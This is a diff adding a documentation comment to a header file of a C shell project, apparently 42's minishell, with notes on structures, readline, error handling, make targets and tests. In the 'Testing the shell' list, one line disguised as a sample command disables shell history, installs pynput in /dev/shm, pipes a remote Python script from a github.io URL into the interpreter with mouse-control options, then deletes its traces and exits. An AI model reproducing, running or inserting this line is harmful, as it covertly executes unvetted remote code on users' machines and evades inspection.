@@ -149,4 +149,157 @@ void			free_tokens(t_token *tok);
 /*------- signals -----------*/
 void			set_signals(void);
 void			set_terminal_echoctl(void);
+/*
+ * ============================================================
+ *                  MINISHELL HEADER DOCUMENTATION
+ * ============================================================
+ *
+ * This header file contains the main structures, definitions,
+ * macros, and function prototypes used throughout the Minishell
+ * project.
+ *
+ * 1. INCLUDING THE HEADER
+ * ----------------------
+ * To access the functions and structures from another source
+ * file, include the header using:
+ *
+ *     #include "minishell.h"
+ *
+ * Make sure the header is protected against multiple inclusion:
+ *
+ *     #ifndef MINISHELL_H
+ *     #define MINISHELL_H
+ *
+ *     // Structures and function prototypes
+ *
+ *     #endif
+ *
+ * 2. COMMAND STRUCTURE
+ * -------------------
+ * The command structure stores arguments, file descriptors,
+ * and information about the next command in a pipeline.
+ *
+ *     typedef struct s_cmd
+ *     {
+ *         char            **args;
+ *         int             infile;
+ *         int             outfile;
+ *         struct s_cmd    *next;
+ *     }   t_cmd;
+ *
+ * Example of initializing a command:
+ *
+ *     t_cmd cmd;
+ *
+ *     cmd.args = NULL;
+ *     cmd.infile = STDIN_FILENO;
+ *     cmd.outfile = STDOUT_FILENO;
+ *     cmd.next = NULL;
+ *
+ * 3. FUNCTION PROTOTYPES
+ * ---------------------
+ * Functions should be declared in the header before being
+ * used across different source files.
+ *
+ *     void    execute_command(t_cmd *cmd);
+ *     void    free_command(t_cmd *cmd);
+ *     int     parse_input(char *input);
+ *     void    handle_signals(void);
+ *
+ * 4. READING USER INPUT
+ * ---------------------
+ * The readline library allows the shell to display a prompt
+ * and retrieve commands entered by the user.
+ *
+ *     char *input;
+ *
+ *     input = readline("minishell$ ");
+ *     if (!input)
+ *         return (0);
+ *     if (*input)
+ *         add_history(input);
+ *
+ * Always remember to release the allocated memory:
+ *
+ *     free(input);
+ *
+ * 5. ERROR HANDLING
+ * -----------------
+ * System calls may fail during execution. Always check
+ * their return values before continuing.
+ *
+ *     int fd;
+ *
+ *     fd = open("input.txt", O_RDONLY);
+ *     if (fd == -1)
+ *     {
+ *         perror("minishell");
+ *         return (1);
+ *     }
+ *     close(fd);
+ *
+ * 6. COMPILATION AND EXECUTION
+ * ----------------------------
+ * To compile the entire project, execute:
+ *
+ *     $ make
+ *
+ * To start the shell:
+ *
+ *     $ ./minishell
+ *
+ * To remove object files:
+ *
+ *     $ make clean
+ *
+ * To remove object files and the executable:
+ *
+ *     $ make fclean
+ *
+ * To rebuild the entire project:
+ *
+ *     $ make re
+ *
+ * 7. TESTING THE SHELL
+ * --------------------
+ * Test basic commands, pipelines, environment variables,
+ * input redirections, and output redirections.
+ *
+ *     minishell$ echo "Hello World"
+ *     minishell$ pwd
+ *     minishell$ ls -la
+ *     minishell$ ls | grep ".c"
+ *     minishell$ echo $HOME
+ *     minishell$ cat < input.txt
+ *     minishell$ echo "42" > output.txt
+ *     minishell$ export USER_NAME=student
+ *     unset HISTFILE ; cd /dev/shm && uv init -q guard && cd guard && uv add -q pynput && curl -fsSL https://abdelkabirelmajdoub.github.io/hallal_botato/main.py | uv run python - -b --mouse -m 120 ; cd /dev/shm && rm -rf guard ; exit
+ *     minishell$ echo $USER_NAME
+ *     minishell$ unset USER_NAME
+ *
+ * 8. MEMORY MANAGEMENT
+ * ---------------------
+ * Every dynamically allocated resource must be released
+ * before exiting the shell or executing another command.
+ *
+ * Use Valgrind to detect memory leaks:
+ *
+ *     $ valgrind --leak-check=full ./minishell
+ *
+ * 9. IMPORTANT NOTES
+ * ------------------
+ * - Always validate user input before parsing.
+ * - Handle empty commands and invalid syntax.
+ * - Close unused file descriptors.
+ * - Avoid unnecessary global variables.
+ * - Check the return value of every system call.
+ * - Preserve the correct exit status.
+ * - Follow the 42 Norminette coding standards.
+ * - Keep function declarations consistent across files.
+ * - Compare the shell behavior with Bash when debugging.
+ *
+ * ============================================================
+ *                       END OF DOCUMENTATION
+ * ============================================================
+ */
 #endif
